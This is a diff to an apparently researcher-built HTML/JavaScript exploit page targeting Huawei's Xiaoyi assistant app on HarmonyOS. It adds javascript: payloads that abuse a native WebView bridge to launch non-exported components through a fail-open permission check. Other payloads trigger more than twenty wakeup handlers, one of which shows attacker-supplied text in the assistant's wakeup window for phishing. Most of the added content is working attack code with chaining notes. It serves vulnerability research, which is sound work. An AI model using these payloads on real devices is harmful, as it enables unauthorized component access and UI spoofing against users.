@@ -68,6 +68,23 @@
 <a id="g3" href="#">G3 摘要服务初始化</a>
 <a id="g4" href="#">G4 通话助理 UI（可能失败）</a>
 <a id="g5" href="#">G5 系统设置 UIExtension（可能失败）</a>
+<a id="g6" href="#" class="key">G6 非导出 WebViewAbility</a>
+<a id="g7" href="#" class="key">G7 非导出 SplitScreenService</a>
+<a id="g8" href="#" class="key">G8 非导出 KitServiceExtension</a>
+
+<h3>H WakeupServiceExtAbility（launch_type 可控，20+ 唤醒类型）</h3>
+<p class="note">
+  <code>WakeupRequestHandler.createHandler(launch_type)</code> 完全由攻击者控制 → 可触发 20+ 个唤醒 handler。<br>
+  <b>H1 最高价值</b>：<code>InputHandler</code> 的 <code>contact_name</code> 攻击者可控 → 写入
+  <code>AppStorage['inputWakeupValue']</code> → <b>小艺唤醒窗口显示攻击者文本（钓鱼）</b>。<br>
+  <b>H2</b>：<code>VoiceHandler</code> 的 5 个参数（launch_type/wakeupStage/wakeupTypeStage/voiceOneshotSupport/deviceConfig）全部可控。
+</p>
+<a id="h1" href="#" class="key">H1 输入唤醒（UI 伪造）</a>
+<a id="h2" href="#" class="key">H2 语音唤醒（5 参数可控）</a>
+<a id="h3" href="#">H3 全屏到 Agent 唤醒</a>
+<a id="h4" href="#">H4 小艺输入法唤醒</a>
+<a id="h5" href="#">H5 电源键唤醒</a>
+<a id="h6" href="#">H6 AI 控件唤醒</a>
 
 <h3>D 已验证核心用例（保留，可复测）</h3>
 <p class="note">这些已实测通过，保留以便回归验证。</p>
@@ -349,6 +366,94 @@ T.g5 = 'javascript:document.write(111);'
   + ',' + codes('cct') + ')';
 
 ['g1', 'g2', 'g3', 'g4', 'g5'].forEach(function (k) {
+  var el = document.getElementById(k);
+  if (el) { el.href = dl(h5(T[k])); }
+});
+
+// ===== G6-G8 非导出组件（验证 checkAbilityCanLaunch 的 fail-open 能否绕过 AMS 的 exported 检查）=====
+// checkAbilityCanLaunch:132-142 —— queryAbilityInfo 抛异常时 return true（fail-open）
+// 实测 G1 已触发：checkAbilityCanLaunch error 17700003 → 放行
+
+// G6 非导出 UIAbility：WebViewAbility（exported=false，加载 WebViewPage，linkUrl 参数）
+T.g6 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&pkg=' + SELF + '&abilityName=WebViewAbility&parameters='
+          + encodeURIComponent('{"linkUrl":"https://www.baidu.com"}'))
+  + ',' + codes('cct') + ')';
+
+// G7 非导出 ServiceExtensionAbility：SplitScreenServiceExtAbility（exported=false）
+T.g7 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&pkg=' + SELF + '&abilityName=SplitScreenServiceExtAbility&appType=service&parameters={}')
+  + ',' + codes('cct') + ')';
+
+// G8 非导出 ServiceExtensionAbility：KitServiceExtension（exported=false）
+T.g8 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes('&pkg=' + SELF + '&abilityName=KitServiceExtension&appType=service&parameters={}')
+  + ',' + codes('cct') + ')';
+
+['g6', 'g7', 'g8'].forEach(function (k) {
+  var el = document.getElementById(k);
+  if (el) { el.href = dl(h5(T[k])); }
+});
+
+// ===== H WakeupServiceExtAbility（launch_type 攻击者可控 → 20+ 唤醒 handler）=====
+// WakeupServiceExtAbility.ets:198 onRequest(want, startId)
+//   → WakeupRequestHandler.handle(want, startId, closeWebCallback)
+//   → createHandler(want.parameters.launch_type)  🔴 攻击者选择 handler
+//   → handler.handle(want, startId)
+// launch_type 常量值：input_wakeup / voice_wakeup / oneshot_wakeup / whisper_wakeup /
+//   full_to_agent_wakeup / celia_inputmethod / power_key / ai_component / background_wakeup / stylus ...
+
+function wakeupParam(json) {
+  return '&pkg=' + SELF + '&abilityName=WakeupServiceExtAbility&appType=service&parameters='
+       + encodeURIComponent(JSON.stringify(json));
+}
+
+// H1 🔴🔴 InputHandler：contact_name 攻击者可控 → AppStorage['inputWakeupValue'] → 唤醒窗口显示攻击者文本
+T.h1 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes(wakeupParam({ launch_type: 'input_wakeup', contact_name: 'CLOUDXLAB_ATTACK_MARKER' }))
+  + ',' + codes('cct') + ')';
+
+// H2 🔴 VoiceHandler：5 个参数可控 → wakeupByVoice() 触发语音唤醒流程
+T.h2 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes(wakeupParam({
+      launch_type: 'voice_wakeup',
+      wakeupStage: 'WAKEUP_LONG_TAKE_ANIM_LEVEL_ONE',
+      wakeupTypeStage: 'WAKEUP_VERSION_2D',
+      voiceOneshotSupport: true,
+      deviceConfig: '{}'
+    }))
+  + ',' + codes('cct') + ')';
+
+// H3 FullToAgentHandler：触发唤醒窗口显示
+T.h3 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes(wakeupParam({ launch_type: 'full_to_agent_wakeup' }))
+  + ',' + codes('cct') + ')';
+
+// H4 CeliaInputMethodHandler：输入法唤醒（STORAGE_KEY_WAKEUP_BY_CELIA_INPUT_METHOD）
+T.h4 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes(wakeupParam({ launch_type: 'celia_inputmethod' }))
+  + ',' + codes('cct') + ')';
+
+// H5 PowerKeyHandler：电源键唤醒
+T.h5 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes(wakeupParam({ launch_type: 'power_key' }))
+  + ',' + codes('cct') + ')';
+
+// H6 AiComponentHandler：AI 控件唤醒（OnAPP 智能体服务）
+T.h6 = 'javascript:document.write(111);'
+  + 'window._localWebNative.openH5UrlByHwBrowser('
+  + codes(wakeupParam({ launch_type: 'ai_component' }))
+  + ',' + codes('cct') + ')';
+
+['h1', 'h2', 'h3', 'h4', 'h5', 'h6'].forEach(function (k) {
   var el = document.getElementById(k);
   if (el) { el.href = dl(h5(T[k])); }
 });
